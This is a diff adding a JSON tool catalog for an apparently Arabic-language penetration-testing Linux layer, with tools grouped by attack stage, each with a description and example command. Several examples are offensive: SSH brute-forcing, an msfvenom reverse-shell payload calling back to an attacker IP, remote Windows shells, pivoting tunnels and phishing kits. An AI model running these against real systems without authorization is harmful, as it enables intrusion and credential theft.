@@ -1,0 +1,1068 @@
+{
+ "schema": 1,
+ "version": "0.1.0",
+ "name_ar": "درع",
+ "name_en": "Der3",
+ "base": "deeplinux-1.0",
+ "tagline": "طبقة أمن سيبراني عربية جوه DEEPLINUX",
+ "levels": {
+  "1": "مبتدئ",
+  "2": "متوسط",
+  "3": "متقدم"
+ },
+ "categories": [
+  {
+   "id": "recon",
+   "ar": "جمع المعلومات",
+   "en": "Reconnaissance",
+   "icon": "search",
+   "blurb": "قبل أي حاجة: اعرف مين موجود على الشبكة، إيه الأجهزة، وإيه الدومينات المرتبطة بالهدف."
+  },
+  {
+   "id": "web",
+   "ar": "فحص الويب",
+   "en": "Web",
+   "icon": "globe",
+   "blurb": "المواقع هي الباب الأول في أغلب الاختبارات: مسارات مخفية، نسخ قديمة، وثغرات جاهزة."
+  },
+  {
+   "id": "pass",
+   "ar": "كلمات المرور",
+   "en": "Passwords",
+   "blurb": "تجربة كلمات المرور وكسر الهاشات وبناء قوائم الكلمات."
+  },
+  {
+   "id": "wifi",
+   "ar": "الشبكات اللاسلكية",
+   "en": "Wireless",
+   "icon": "wifi",
+   "blurb": "الواي فاي: رصد الشبكات حواليك وتحليلها واختبار تشفيرها."
+  },
+  {
+   "id": "mitm",
+   "ar": "اعتراض الشبكة",
+   "en": "Sniffing & MITM",
+   "icon": "network",
+   "blurb": "تشوف اللي بيعدّي على الشبكة وتفهمه، وده أساس كتير من الهجمات الداخلية."
+  },
+  {
+   "id": "exploit",
+   "ar": "الاستغلال",
+   "en": "Exploitation",
+   "icon": "bug",
+   "blurb": "تحويل الثغرة اللي لقيتها لسيطرة فعلية على الجهاز."
+  },
+  {
+   "id": "post",
+   "ar": "بعد الاختراق",
+   "en": "Post-Exploitation",
+   "icon": "terminal",
+   "blurb": "بعد ما تدخل: تتحرك جوه الشبكة، تجيب صلاحيات أعلى، وتوصل للأجهزة التانية."
+  },
+  {
+   "id": "forensics",
+   "ar": "التحليل الجنائي",
+   "en": "Forensics",
+   "icon": "disk",
+   "blurb": "تفك الملفات، تستعيد المحذوف، وتحلل برنامج مش معروف من غير ما تشغله."
+  }
+ ],
+ "tools": [
+  {
+   "id": "nmap",
+   "cmd": "nmap",
+   "pkg": "nmap",
+   "cat": "recon",
+   "lvl": 1,
+   "ar": "فاحص الشبكات",
+   "desc": "بيفحص الأجهزة والبورتات المفتوحة على الشبكة، ويعرف الخدمة الشغالة على كل بورت ونظام التشغيل. الأداة الأولى في أي شغل شبكات.",
+   "example": "nmap -sV -T4 192.168.1.0/24",
+   "tags": [
+    "شبكة",
+    "بورتات",
+    "network",
+    "ports",
+    "scan"
+   ]
+  },
+  {
+   "id": "rustscan",
+   "cmd": "rustscan",
+   "pkg": "rustscan",
+   "cat": "recon",
+   "lvl": 2,
+   "ar": "فاحص سريع",
+   "desc": "بيفحص الـ65 ألف بورت في ثواني، وبعدين بيسلّم البورتات المفتوحة لنماب عشان يفحصها بالتفصيل. أسرع بداية من nmap لوحده.",
+   "example": "rustscan -a 10.10.10.5 -- -sV",
+   "tags": [
+    "شبكة",
+    "بورتات",
+    "سريع",
+    "fast",
+    "ports"
+   ]
+  },
+  {
+   "id": "arp-scan",
+   "cmd": "arp-scan",
+   "pkg": "arp-scan",
+   "cat": "recon",
+   "lvl": 1,
+   "ar": "كاشف أجهزة الشبكة",
+   "desc": "بيسأل الشبكة المحلية مين موجود فعلاً ويرجّع الـIP والـMAC address لكل جهاز، وكمان الشركة المصنّعة من الـMAC.",
+   "example": "sudo arp-scan -l",
+   "tags": [
+    "شبكة محلية",
+    "mac",
+    "lan",
+    "أجهزة"
+   ]
+  },
+  {
+   "id": "netdiscover",
+   "cmd": "netdiscover",
+   "pkg": "netdiscover",
+   "cat": "recon",
+   "lvl": 1,
+   "ar": "مستكشف الواي فاي",
+   "desc": "بيكتشف الأجهزة على شبكة لاسلكية من غير ما يحتاج DHCP، وبيوريك كل جهاز أول ما يدخل الشبكة.",
+   "example": "sudo netdiscover -r 192.168.1.0/24",
+   "tags": [
+    "واي فاي",
+    "شبكة",
+    "wifi",
+    "hosts"
+   ]
+  },
+  {
+   "id": "dnsrecon",
+   "cmd": "dnsrecon",
+   "pkg": "dnsrecon",
+   "cat": "recon",
+   "lvl": 2,
+   "ar": "فاحص الدي إن إس",
+   "desc": "بيجمع كل حاجة عن الدومين من الـDNS: سجلات، سيرفرات بريد، ومحاولة نقل المنطقة (zone transfer) لو السيرفر مفتوح.",
+   "example": "dnsrecon -d example.com",
+   "tags": [
+    "dns",
+    "دومين",
+    "domain",
+    "records"
+   ]
+  },
+  {
+   "id": "dnsenum",
+   "cmd": "dnsenum",
+   "pkg": "dnsenum",
+   "cat": "recon",
+   "lvl": 2,
+   "ar": "باحث السبردومينات",
+   "desc": "بيدور على سجلات DNS ويجرّب يكتشف السبردومينات من قوائم جاهزة، وبيشتغل مع جوجل كمان.",
+   "example": "dnsenum example.com",
+   "tags": [
+    "dns",
+    "subdomains",
+    "سبردومين"
+   ]
+  },
+  {
+   "id": "fierce",
+   "cmd": "fierce",
+   "pkg": "fierce",
+   "cat": "recon",
+   "lvl": 2,
+   "ar": "مكتشف النطاقات",
+   "desc": "بيكتشف السبردومينات والـIPs المرتبطة بالدومين، وبيكشف لو الدومين مستخدم في مكان تاني (wildcard).",
+   "example": "fierce --domain example.com",
+   "tags": [
+    "dns",
+    "subdomains",
+    "دومين"
+   ]
+  },
+  {
+   "id": "theharvester",
+   "cmd": "theHarvester",
+   "pkg": "theharvester",
+   "cat": "recon",
+   "lvl": 2,
+   "ar": "جامع المعلومات",
+   "desc": "بيلم إيميلات وأسماء موظفين وأجهزة وسبردومينات من محركات البحث والمصادر العامة. بداية ممتازة لهندسة اجتماعية.",
+   "example": "theHarvester -d example.com -b bing",
+   "tags": [
+    "emails",
+    "osint",
+    "إيميلات",
+    "أسماء"
+   ]
+  },
+  {
+   "id": "amass",
+   "cmd": "amass",
+   "pkg": "amass",
+   "cat": "recon",
+   "lvl": 3,
+   "ar": "خريطة النطاق",
+   "desc": "أقوى أداة لتخطيط نطاق شركة كاملة: سبردومينات وعلاقات بينها وIPs، بتربط مصادر كتير مع بعض.",
+   "example": "amass enum -d example.com",
+   "tags": [
+    "osint",
+    "subdomains",
+    "نطاق",
+    "asset"
+   ]
+  },
+  {
+   "id": "subfinder",
+   "cmd": "subfinder",
+   "pkg": "subfinder",
+   "cat": "recon",
+   "lvl": 2,
+   "ar": "سريع في السبردومينات",
+   "desc": "بيطلع السبردومينات بسرعة من عشرات المصادر، وبيطلع نتيجة نضيفة تقدر تبني عليها.",
+   "example": "subfinder -d example.com -silent",
+   "tags": [
+    "subdomains",
+    "سبردومين",
+    "fast"
+   ]
+  },
+  {
+   "id": "nikto",
+   "cmd": "nikto",
+   "pkg": "nikto",
+   "cat": "web",
+   "lvl": 1,
+   "ar": "فاحص السيرفرات",
+   "desc": "بيفحص سيرفر الويب ويطلع ملفات خطرة وإصدارات قديمة وإعدادات غلط. أول أداة تتحط على أي موقع.",
+   "example": "nikto -h http://target.com",
+   "tags": [
+    "ويب",
+    "سيرفر",
+    "web",
+    "server",
+    "scan"
+   ]
+  },
+  {
+   "id": "whatweb",
+   "cmd": "whatweb",
+   "pkg": "whatweb",
+   "cat": "web",
+   "lvl": 1,
+   "ar": "بصمة الموقع",
+   "desc": "بيعرف الموقع مبني بإيه: CMS، نسخة، سيرفر، إضافات. البصمة دي بتحدد أي ثغرة تجربها بعدها.",
+   "example": "whatweb http://target.com",
+   "tags": [
+    "fingerprint",
+    "cms",
+    "بصمة",
+    "نسخة"
+   ]
+  },
+  {
+   "id": "wafw00f",
+   "cmd": "wafw00f",
+   "pkg": "wafw00f",
+   "cat": "web",
+   "lvl": 2,
+   "ar": "كاشف جدار الحماية",
+   "desc": "بيكتشف لو الموقع وراه WAF (جدار حماية) وإيه نوعه، عشان تعرف تعدّل طريقتك قبل ما تتقفل.",
+   "example": "wafw00f https://target.com",
+   "tags": [
+    "waf",
+    "حماية",
+    "detect"
+   ]
+  },
+  {
+   "id": "gobuster",
+   "cmd": "gobuster",
+   "pkg": "gobuster",
+   "cat": "web",
+   "lvl": 1,
+   "ar": "باحث المسارات",
+   "desc": "بيدوّر على مجلدات وملفات مخفية في الموقع بقائمة كلمات، وده اللي بيكشف لوحة إدارة أو نسخة احتياطية منسية.",
+   "example": "gobuster dir -u http://target.com -w /usr/share/wordlists/dirb/common.txt",
+   "tags": [
+    "dirs",
+    "fuzz",
+    "مسارات",
+    "wordlist"
+   ]
+  },
+  {
+   "id": "ffuf",
+   "cmd": "ffuf",
+   "pkg": "ffuf",
+   "cat": "web",
+   "lvl": 2,
+   "ar": "فازّ سريع",
+   "desc": "بيدوّر بسرعة كبيرة جداً في المسارات والبارامترات والسبردومينات، وبيعرف يفلتر الردود الزيادة لوحده.",
+   "example": "ffuf -u http://target.com/FUZZ -w /usr/share/wordlists/dirb/common.txt",
+   "tags": [
+    "fuzz",
+    "fast",
+    "dirs",
+    "params"
+   ]
+  },
+  {
+   "id": "feroxbuster",
+   "cmd": "feroxbuster",
+   "pkg": "feroxbuster",
+   "cat": "web",
+   "lvl": 2,
+   "ar": "باحث متفرّع",
+   "desc": "زي gobuster بس بيكمل لوحده جوه أي مجلد يلاقيه، فبيكشف شجرة الموقع كاملة من غير ما تكرر الأمر.",
+   "example": "feroxbuster -u http://target.com",
+   "tags": [
+    "recursive",
+    "dirs",
+    "مسارات"
+   ]
+  },
+  {
+   "id": "wpscan",
+   "cmd": "wpscan",
+   "pkg": "wpscan",
+   "cat": "web",
+   "lvl": 2,
+   "ar": "فاحص ووردبريس",
+   "desc": "مخصص لووردبريس: نسخة الووردبريس، الإضافات المثبتة، المستخدمين، وكلمات المرور الضعيفة. أغلب مواقع مصر ووردبريس.",
+   "example": "wpscan --url http://target.com --enumerate u",
+   "tags": [
+    "wordpress",
+    "cms",
+    "ووردبريس",
+    "plugins"
+   ]
+  },
+  {
+   "id": "nuclei",
+   "cmd": "nuclei",
+   "pkg": "nuclei",
+   "cat": "web",
+   "lvl": 2,
+   "ar": "فاحص القوالب",
+   "desc": "بيشغّل آلاف قوالب جاهزة لأشهر الثغرات والمكشوفات على الهدف في مرة واحدة، وبيتحدث كل فترة.",
+   "example": "nuclei -u http://target.com",
+   "tags": [
+    "templates",
+    "cve",
+    "ثغرات",
+    "scan"
+   ]
+  },
+  {
+   "id": "sqlmap",
+   "cmd": "sqlmap",
+   "pkg": "sqlmap",
+   "cat": "web",
+   "lvl": 2,
+   "ar": "حقن SQL",
+   "desc": "أشهر أداة لاكتشاف واستغلال حقن SQL، وبتقدر تسحب قاعدة البيانات كاملة لو الثغرة موجودة.",
+   "example": "sqlmap -u \"http://target.com/item.php?id=1\" --batch",
+   "tags": [
+    "sqli",
+    "database",
+    "حقن",
+    "db"
+   ]
+  },
+  {
+   "id": "commix",
+   "cmd": "commix",
+   "pkg": "commix",
+   "cat": "web",
+   "lvl": 2,
+   "ar": "حقن الأوامر",
+   "desc": "بيكتشف ثغرات حقن أوامر النظام في الفورمات، ولو نجح بيوصلك لشل على السيرفر.",
+   "example": "commix --url=\"http://target.com/ping.php?ip=127.0.0.1\"",
+   "tags": [
+    "rce",
+    "command injection",
+    "أوامر"
+   ]
+  },
+  {
+   "id": "xsser",
+   "cmd": "xsser",
+   "pkg": "xsser",
+   "cat": "web",
+   "lvl": 2,
+   "ar": "ثغرات XSS",
+   "desc": "بيختبر ثغرات XSS في الصفحات والبارامترات، وبيعمل تقرير باللي نجح.",
+   "example": "xsser -u \"http://target.com/search.php?q=1\"",
+   "tags": [
+    "xss",
+    "javascript",
+    "سكربت"
+   ]
+  },
+  {
+   "id": "burpsuite",
+   "cmd": "burpsuite",
+   "pkg": "burpsuite",
+   "cat": "web",
+   "lvl": 3,
+   "ar": "بروكسي الاعتراض",
+   "desc": "بروكسي بيوقف كل طلب بين المتصفح والموقع عشان تعدّله بإيدك. العمود الفقري لأي فحص ويب يدوي.",
+   "example": "burpsuite",
+   "tags": [
+    "proxy",
+    "intercept",
+    "اعتراض",
+    "web"
+   ]
+  },
+  {
+   "id": "zaproxy",
+   "cmd": "zaproxy",
+   "pkg": "zaproxy",
+   "cat": "web",
+   "lvl": 3,
+   "ar": "بديل مفتوح للبروكسي",
+   "desc": "بديل مفتوح المصدر لبروكسي الفحص، فيه سكانر تلقائي وواجهة كاملة، ومناسب للتقارير الرسمية.",
+   "example": "zaproxy",
+   "tags": [
+    "proxy",
+    "scanner",
+    "owasp",
+    "web"
+   ]
+  },
+  {
+   "id": "hydra",
+   "cmd": "hydra",
+   "pkg": "hydra",
+   "cat": "pass",
+   "lvl": 1,
+   "ar": "تجربة كلمات المرور",
+   "desc": "بيجرّب قائمة كلمات مرور على خدمات زي SSH و FTP ولوحات الدخول، بأسماء مستخدمين معروفة أو قائمة.",
+   "example": "hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.5",
+   "tags": [
+    "brute force",
+    "ssh",
+    "login",
+    "كلمات",
+    "اختراق",
+    "باسورد"
+   ]
+  },
+  {
+   "id": "john",
+   "cmd": "john",
+   "pkg": "john",
+   "cat": "pass",
+   "lvl": 2,
+   "ar": "كاسر الهاشات",
+   "desc": "بياخد ملف هاشات (من /etc/shadow أو من قاعدة بيانات) ويجرّب يرجّع كلمات المرور الأصلية.",
+   "example": "john --wordlist=/usr/share/wordlists/rockyou.txt hash.txt",
+   "tags": [
+    "hash",
+    "هاش",
+    "crack",
+    "shadow",
+    "اختراق",
+    "باسورد"
+   ]
+  },
+  {
+   "id": "hashcat",
+   "cmd": "hashcat",
+   "pkg": "hashcat",
+   "cat": "pass",
+   "lvl": 2,
+   "ar": "كسر بالكرت",
+   "desc": "أسرع أداة لكسر الهاشات لأنها بتستخدم كرت الشاشة، وبتدعم مئات الأنواع من الهاشات.",
+   "example": "hashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt",
+   "tags": [
+    "gpu",
+    "hash",
+    "crack",
+    "هاش",
+    "اختراق",
+    "باسورد"
+   ]
+  },
+  {
+   "id": "crunch",
+   "cmd": "crunch",
+   "pkg": "crunch",
+   "cat": "pass",
+   "lvl": 1,
+   "ar": "مولّد الكلمات",
+   "desc": "بيولّد قائمة كلمات بقواعد انت تحددها: الطول، الحروف، الأرقام، أو نمط ثابت زي pass1234.",
+   "example": "crunch 6 6 0123456789 -o pins.txt",
+   "tags": [
+    "wordlist",
+    "generate",
+    "قائمة",
+    "توليد",
+    "اختراق",
+    "باسورد"
+   ]
+  },
+  {
+   "id": "cewl",
+   "cmd": "cewl",
+   "pkg": "cewl",
+   "cat": "pass",
+   "lvl": 1,
+   "ar": "كلمات من الموقع",
+   "desc": "بيسحب كلمات من صفحات الموقع نفسه ويعمل منها قائمة، لأن الناس بتحط كلمات من شغلهم في الباسورد.",
+   "example": "cewl http://target.com -d 2 -m 5 -w words.txt",
+   "tags": [
+    "wordlist",
+    "crawl",
+    "كلمات",
+    "osint",
+    "اختراق",
+    "باسورد"
+   ]
+  },
+  {
+   "id": "wordlists",
+   "cmd": "ls",
+   "pkg": "wordlists",
+   "cat": "pass",
+   "lvl": 1,
+   "ar": "قوائم الكلمات",
+   "desc": "حزمة قوائم الكلمات الجاهزة اللي بتيجي مع النظام: rockyou لكلمات المرور، و dirb و dirbuster لمسارات المواقع.",
+   "example": "ls /usr/share/wordlists",
+   "tags": [
+    "wordlist",
+    "rockyou",
+    "قوائم",
+    "lists",
+    "اختراق",
+    "باسورد"
+   ]
+  },
+  {
+   "id": "aircrack-ng",
+   "cmd": "aircrack-ng",
+   "pkg": "aircrack-ng",
+   "cat": "wifi",
+   "lvl": 2,
+   "ar": "كسر الواي فاي",
+   "desc": "الحزمة الأم للواي فاي: تحوّل الكارت لوضع المراقبة، تسجل الترافيك، وتكسر تشفير WEP و WPA.",
+   "example": "sudo aircrack-ng -w /usr/share/wordlists/rockyou.txt capture.cap",
+   "tags": [
+    "wifi",
+    "wpa",
+    "handshake",
+    "لاسلكي"
+   ]
+  },
+  {
+   "id": "wifite",
+   "cmd": "wifite",
+   "pkg": "wifite",
+   "cat": "wifi",
+   "lvl": 1,
+   "ar": "أوتوماتيك الواي فاي",
+   "desc": "بيشغّل كل خطوات aircrack لوحده: يرصد الشبكات، يختار، يسجل، ويحاول يكسر. أسهل بداية للاسلكي.",
+   "example": "sudo wifite",
+   "tags": [
+    "wifi",
+    "auto",
+    "أوتوماتيك",
+    "لاسلكي"
+   ]
+  },
+  {
+   "id": "reaver",
+   "cmd": "reaver",
+   "pkg": "reaver",
+   "cat": "wifi",
+   "lvl": 2,
+   "ar": "هجوم WPS",
+   "desc": "بيهاجم خاصية WPS في الراوترات القديمة، ولو الراوتر فيه WPS شغال بيجيب الباسورد من غير ما يكسره.",
+   "example": "sudo reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv",
+   "tags": [
+    "wps",
+    "router",
+    "راوتر",
+    "لاسلكي"
+   ]
+  },
+  {
+   "id": "kismet",
+   "cmd": "kismet",
+   "pkg": "kismet",
+   "cat": "wifi",
+   "lvl": 2,
+   "ar": "راصد الشبكات",
+   "desc": "بيرصد كل الشبكات والأجهزة اللاسلكية حواليك ويشتغل في الخلفية، وبيوريك الأجهزة المخفية كمان.",
+   "example": "sudo kismet",
+   "tags": [
+    "wifi",
+    "scan",
+    "رصد",
+    "لاسلكي"
+   ]
+  },
+  {
+   "id": "bettercap",
+   "cmd": "bettercap",
+   "pkg": "bettercap",
+   "cat": "wifi",
+   "lvl": 3,
+   "ar": "إطار الاعتراض",
+   "desc": "إطار كامل لهجمات الشبكة والواي فاي: اعتراض، تزوير ARP و DNS، وسكربتات جاهزة. أداة محترفين.",
+   "example": "sudo bettercap -iface wlan0",
+   "tags": [
+    "mitm",
+    "wifi",
+    "arp",
+    "اعتراض"
+   ]
+  },
+  {
+   "id": "responder",
+   "cmd": "responder",
+   "pkg": "responder",
+   "cat": "mitm",
+   "lvl": 2,
+   "ar": "صايد الهاشات",
+   "desc": "بيرد على طلبات الأسماء في الشبكة (LLMNR و NBT-NS) وبيجيب هاشات ويندوز من الأجهزة اللي بتدور على موارد.",
+   "example": "sudo responder -I eth0 -wv",
+   "tags": [
+    "llmnr",
+    "hash",
+    "windows",
+    "شبكة"
+   ]
+  },
+  {
+   "id": "wireshark",
+   "cmd": "wireshark",
+   "pkg": "wireshark",
+   "cat": "mitm",
+   "lvl": 2,
+   "ar": "تحليل الحزم",
+   "desc": "أشهر برنامج لتحليل الحزم بالواجهة الرسومية، بيفك مئات البروتوكولات وبيوريك اللي بيعدّي بالتفصيل.",
+   "example": "wireshark",
+   "tags": [
+    "packets",
+    "pcap",
+    "حزم",
+    "تحليل"
+   ]
+  },
+  {
+   "id": "tcpdump",
+   "cmd": "tcpdump",
+   "pkg": "tcpdump",
+   "cat": "mitm",
+   "lvl": 2,
+   "ar": "تسجيل الحزم",
+   "desc": "بيسجل الحزم من الترمنال ويحفظها في ملف تقدر تفتحه في wireshark بعدين. موجود على أي سيرفر لينكس.",
+   "example": "sudo tcpdump -i eth0 -w capture.pcap",
+   "tags": [
+    "packets",
+    "pcap",
+    "cli",
+    "حزم"
+   ]
+  },
+  {
+   "id": "mitmproxy",
+   "cmd": "mitmproxy",
+   "pkg": "mitmproxy",
+   "cat": "mitm",
+   "lvl": 3,
+   "ar": "بروكسي تفاعلي",
+   "desc": "بروكسي HTTPS تفاعلي في الترمنال: تشوف كل طلب، تعدّله، وتعيد إرساله. مفيد جداً لتطبيقات الموبايل.",
+   "example": "mitmproxy",
+   "tags": [
+    "https",
+    "proxy",
+    "اعتراض",
+    "mobile"
+   ]
+  },
+  {
+   "id": "netcat",
+   "cmd": "netcat",
+   "pkg": "netcat",
+   "cat": "mitm",
+   "lvl": 1,
+   "ar": "السكينة السويسرية",
+   "desc": "أداة اتصال مباشر بين أي جهازين: تستقبل اتصال، تفتح شل، تنقل ملف، أو تختبر بورت. بسيطة وأساسية.",
+   "example": "netcat -lvnp 4444",
+   "tags": [
+    "shell",
+    "tcp",
+    "اتصال",
+    "reverse"
+   ]
+  },
+  {
+   "id": "metasploit-framework",
+   "cmd": "msfconsole",
+   "pkg": "metasploit-framework",
+   "cat": "exploit",
+   "lvl": 2,
+   "ar": "إطار الاستغلال",
+   "desc": "أشهر إطار استغلال في العالم: قاعدة ثغرات جاهزة، بايلودات، وجلسات تحكم في مكان واحد. msfconsole هو اللي بيفتحه.",
+   "example": "msfconsole",
+   "tags": [
+    "msf",
+    "exploit",
+    "payload",
+    "استغلال",
+    "اختراق",
+    "هاكر"
+   ]
+  },
+  {
+   "id": "msfvenom",
+   "cmd": "msfvenom",
+   "pkg": "metasploit-framework",
+   "cat": "exploit",
+   "lvl": 3,
+   "ar": "صانع البايلود",
+   "desc": "بيصنع بايلود مخصص (exe أو apk أو غيرها) وتحطه في الجهاز الهدف، وبيرجّع اتصال لميتاسبلويت.",
+   "example": "msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.2 LPORT=4444 -f elf -o shell.elf",
+   "tags": [
+    "payload",
+    "reverse shell",
+    "بايلود",
+    "msf",
+    "اختراق",
+    "هاكر"
+   ]
+  },
+  {
+   "id": "searchsploit",
+   "cmd": "searchsploit",
+   "pkg": "exploitdb",
+   "cat": "exploit",
+   "lvl": 1,
+   "ar": "مكتبة الاستغلالات",
+   "desc": "بيبحث في مستودع Exploit-DB أوفلاين: تكتب اسم البرنامج ونسخته ويرجّع لك استغلالات جاهزة بكود.",
+   "example": "searchsploit apache 2.4",
+   "tags": [
+    "exploitdb",
+    "cve",
+    "استغلال",
+    "search",
+    "اختراق",
+    "هاكر"
+   ]
+  },
+  {
+   "id": "setoolkit",
+   "cmd": "setoolkit",
+   "pkg": "set",
+   "cat": "exploit",
+   "lvl": 2,
+   "ar": "الهندسة الاجتماعية",
+   "desc": "أدوات هندسة اجتماعية جاهزة: صفحة دخول مزيّفة، إيميل تصيّد، وحمّالات بايلود. الهدف بني آدم مش سيرفر.",
+   "example": "sudo setoolkit",
+   "tags": [
+    "phishing",
+    "social",
+    "تصيد",
+    "هندسة",
+    "اختراق",
+    "هاكر"
+   ]
+  },
+  {
+   "id": "armitage",
+   "cmd": "armitage",
+   "pkg": "armitage",
+   "cat": "exploit",
+   "lvl": 3,
+   "ar": "واجهة ميتاسبلويت",
+   "desc": "واجهة رسومية فوق ميتاسبلويت، بتخليك تشوف الأجهزة وتختار الثغرة بالضغط بدل الأوامر.",
+   "example": "armitage",
+   "tags": [
+    "msf",
+    "gui",
+    "واجهة",
+    "استغلال",
+    "اختراق",
+    "هاكر"
+   ]
+  },
+  {
+   "id": "netexec",
+   "cmd": "netexec",
+   "pkg": "netexec",
+   "cat": "post",
+   "lvl": 2,
+   "ar": "إدارة شبكات ويندوز",
+   "desc": "بيجرّب بيانات الدخول على شبكة ويندوز كاملة وينفذ أوامر، وده اللي بيكشف إن نفس الباسورد شغال على كل الأجهزة.",
+   "example": "netexec smb 10.10.10.0/24 -u user -p 'Password123'",
+   "tags": [
+    "smb",
+    "active directory",
+    "ويندوز",
+    "nxc",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "impacket-scripts",
+   "cmd": "impacket-psexec",
+   "pkg": "impacket-scripts",
+   "cat": "post",
+   "lvl": 3,
+   "ar": "سكربتات ويندوز",
+   "desc": "مجموعة سكربتات بيثون لبروتوكولات ويندوز: تنفيذ أوامر عن بعد، سحب أسرار، والتحرك جوه الدومين.",
+   "example": "impacket-psexec user:pass@10.10.10.5",
+   "tags": [
+    "smb",
+    "wmi",
+    "windows",
+    "دومين",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "evil-winrm",
+   "cmd": "evil-winrm",
+   "pkg": "evil-winrm",
+   "cat": "post",
+   "lvl": 2,
+   "ar": "شل ويندوز",
+   "desc": "بيديك شل تفاعلي على ويندوز عن طريق WinRM لو عندك يوزر وباسورد أو هاش. أنضف من psexec.",
+   "example": "evil-winrm -i 10.10.10.5 -u user -p pass",
+   "tags": [
+    "winrm",
+    "shell",
+    "windows",
+    "شل",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "smbmap",
+   "cmd": "smbmap",
+   "pkg": "smbmap",
+   "cat": "post",
+   "lvl": 2,
+   "ar": "مشاركات الشبكة",
+   "desc": "بيوريك المشاركات المشتركة على جهاز ويندوز وصلاحيتك على كل واحدة: تقرا بس ولا تكتب كمان.",
+   "example": "smbmap -H 10.10.10.5",
+   "tags": [
+    "smb",
+    "shares",
+    "مشاركات",
+    "ويندوز",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "enum4linux",
+   "cmd": "enum4linux",
+   "pkg": "enum4linux",
+   "cat": "post",
+   "lvl": 1,
+   "ar": "جامع معلومات ويندوز",
+   "desc": "بيجمع مستخدمين وجروبات وأجهزة من ويندوز أو سامبا بضغطة واحدة، وده أول ما تعمله على أي IP ويندوز.",
+   "example": "enum4linux -a 10.10.10.5",
+   "tags": [
+    "smb",
+    "users",
+    "مستخدمين",
+    "ويندوز",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "chisel",
+   "cmd": "chisel",
+   "pkg": "chisel",
+   "cat": "post",
+   "lvl": 3,
+   "ar": "نفق الخروج",
+   "desc": "بينشئ نفق TCP عبر HTTP، فبيخليك توصل لشبكة داخلية مقفولة من جهاز انت مسيطر عليه. أساس التحرك جوه الشبكة.",
+   "example": "chisel client http://10.10.10.5:8080 R:socks",
+   "tags": [
+    "tunnel",
+    "pivot",
+    "نفق",
+    "socks",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "proxychains4",
+   "cmd": "proxychains4",
+   "pkg": "proxychains4",
+   "cat": "post",
+   "lvl": 2,
+   "ar": "تشغيل من بروكسي",
+   "desc": "بيخلي أي أداة تعدّي من بروكسي (SOCKS أو TOR) من غير ما الأداة نفسها تعرف. بيتكلم مع chisel و ssh.",
+   "example": "proxychains4 nmap -sT -Pn 10.10.10.5",
+   "tags": [
+    "proxy",
+    "tor",
+    "pivot",
+    "بروكسي",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "sshuttle",
+   "cmd": "sshuttle",
+   "pkg": "sshuttle",
+   "cat": "post",
+   "lvl": 2,
+   "ar": "في بي إن بالـSSH",
+   "desc": "بيعمل VPN كامل عن طريق SSH من غير أي إعداد على السيرفر، فتقدر تفتح الشبكة الداخلية كلها.",
+   "example": "sshuttle -r user@10.10.10.5 10.10.10.0/24",
+   "tags": [
+    "vpn",
+    "ssh",
+    "pivot",
+    "نفق",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "socat",
+   "cmd": "socat",
+   "pkg": "socat",
+   "cat": "post",
+   "lvl": 3,
+   "ar": "موصّل أي حاجتين",
+   "desc": "بيوصل بين أي حاجتين: سوكيت بملف، بورت ببورت، أو سيريال بجهاز. أقوى من netcat بس محتاج فهم.",
+   "example": "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:80",
+   "tags": [
+    "tunnel",
+    "relay",
+    "forward",
+    "موصل",
+    "اختراق",
+    "تحرك"
+   ]
+  },
+  {
+   "id": "autopsy",
+   "cmd": "autopsy",
+   "pkg": "autopsy",
+   "cat": "forensics",
+   "lvl": 2,
+   "ar": "تحليل الأقراص",
+   "desc": "واجهة رسومية لتحليل صورة قرص بعد حادثة: ملفات محذوفة، صور، سجل متصفح، وجدول زمني للأحداث.",
+   "example": "autopsy",
+   "tags": [
+    "disk",
+    "image",
+    "تحليل",
+    "incident"
+   ]
+  },
+  {
+   "id": "binwalk",
+   "cmd": "binwalk",
+   "pkg": "binwalk",
+   "cat": "forensics",
+   "lvl": 2,
+   "ar": "فك الملفات المتشابكة",
+   "desc": "بيكتشف ويفك الملفات المتشابكة جوه ملف واحد (فيرموير، صورة، أرشيف مخفي). أساس تحليل فيرموير الراوترات.",
+   "example": "binwalk -e firmware.bin",
+   "tags": [
+    "firmware",
+    "extract",
+    "فيرموير",
+    "فك"
+   ]
+  },
+  {
+   "id": "foremost",
+   "cmd": "foremost",
+   "pkg": "foremost",
+   "cat": "forensics",
+   "lvl": 2,
+   "ar": "استعادة المحذوف",
+   "desc": "بيستعيد ملفات محذوفة من صورة قرص بالبحث عن بصمة أنواع الملفات، حتى لو نظام الملفات تلف.",
+   "example": "foremost -i disk.img -o out",
+   "tags": [
+    "recovery",
+    "carving",
+    "استعادة",
+    "محذوف"
+   ]
+  },
+  {
+   "id": "steghide",
+   "cmd": "steghide",
+   "pkg": "steghide",
+   "cat": "forensics",
+   "lvl": 1,
+   "ar": "إخفاء جوه الصور",
+   "desc": "بيخفي بيانات جوه صورة أو ملف صوت، وبيطلعها تاني بكلمة سر. أداة إخفاء معلومات مش تشفير.",
+   "example": "steghide extract -sf image.jpg",
+   "tags": [
+    "stego",
+    "image",
+    "إخفاء",
+    "صورة"
+   ]
+  },
+  {
+   "id": "radare2",
+   "cmd": "r2",
+   "pkg": "radare2",
+   "cat": "forensics",
+   "lvl": 3,
+   "ar": "هندسة عكسية",
+   "desc": "إطار هندسة عكسية كامل في الترمنال: تفكيك، تحليل، تصحيح، وتعديل أي ملف تنفيذي.",
+   "example": "r2 ./binary",
+   "tags": [
+    "reverse",
+    "disasm",
+    "هندسة",
+    "تحليل"
+   ]
+  },
+  {
+   "id": "ghidra",
+   "cmd": "ghidra",
+   "pkg": "ghidra",
+   "cat": "forensics",
+   "lvl": 3,
+   "ar": "مفكك برامج",
+   "desc": "أداة من NSA بتفك البرامج وترجّع كود شبه C، فتقدر تفهم البرنامج من غير ما تشغله.",
+   "example": "ghidra",
+   "tags": [
